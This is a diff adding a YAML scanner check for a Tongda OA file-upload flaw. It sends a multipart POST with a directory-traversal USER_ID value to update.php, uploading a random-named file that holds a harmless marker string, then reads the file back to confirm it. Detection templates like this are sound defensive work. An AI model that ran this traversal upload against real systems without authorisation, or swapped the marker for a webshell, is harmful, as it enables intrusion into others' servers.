@@ -1,0 +1,93 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2908
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /general/hr/manage/staff_info/update.php?USER_ID=../../general/reportshop/workshop/report/attachment-remark/tongda
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      -----------------------------17518323986548992951984057104
+      Content-Disposition: form-data; name="ATTACHMENT"; filename="$fn.log"
+      Content-Type: text/plain
+
+
+      TSSECHOPROBE7361
+      -----------------------------17518323986548992951984057104
+      Content-Disposition: form-data; name="submit"
+
+      保存
+      -----------------------------17518323986548992951984057104--
+    AdditionalParams: $fn=tss{{randAlpha:6}}
+    Remark: 第1步：上传随机名探测文件（内容为无害标记串，非 webshell）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /$up
+    Headers: ""
+    PostData: ""
+    AdditionalParams: |-
+      $p=regexExtract(GetRespBody(0), [\w/.-]*$fn\.[a-z0-9]{2,4})
+      $up=trimLeft($p, /)
+    Remark: 第2步：从上传响应中提取文件路径并回读，验证标记串
+    ExecuteCondition: isNotEmpty($up)
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: TSSECHOPROBE7361
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - php
+Tech:
+  - tongda
+Tags:
+  - rce
+  - upload
+  - lfi
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 通达OA update存在后台文件包含漏洞
+    Description: |-
+      通达OA是由北京通达信科科技有限公司自主研发的协同办公自动化系统，包括流程审批、行政办公、日常事务、数据统计分析、即时通讯、移动办公等。通达OA v11.8及以下存在文件上传接口，可上传 .user.ini 文件包含有PHP语句的文件导致命令执行。
+      两步回读验证：第 1 步上传随机文件名的无害标记文件（内容 TSSECHOPROBE7361，非 webshell）；第 2 步从上传响应中提取文件路径（提取不到则终止，不发送回读请求），回读验证标记串。
+      服务端重命名上传文件、响应不包含文件路径或禁止脚本扩展解析时漏报。上传内容为无害探测标记，非 webshell。
+    Solution: 对上传文件做扩展名与内容白名单校验；存储目录与执行权限隔离；升级官方修复版本。
+    AffectedProducts: app.name="通达 OA" - 登录页面
+  en:
+    Name: Tongda OA Arbitrary File Upload (Fetch-back Verify)
+    Description: |-
+      Two-step fetch-back: step 1 uploads a harmless marker file with a random name (content TSSECHOPROBE7361, no webshell); step 2 extracts the upload path from the response (stops early when absent) and reads it back to confirm the marker.
+      Misses when the server renames uploads, the response omits the path, or script extensions are blocked. The upload content is a harmless probe marker, not a webshell.
+    Solution: Whitelist-validate uploaded file extensions and content; isolate storage from execution; upgrade to the official fixed version.
+    AffectedProducts: Tongda OA
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/mk16nkl6nea6imgq
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
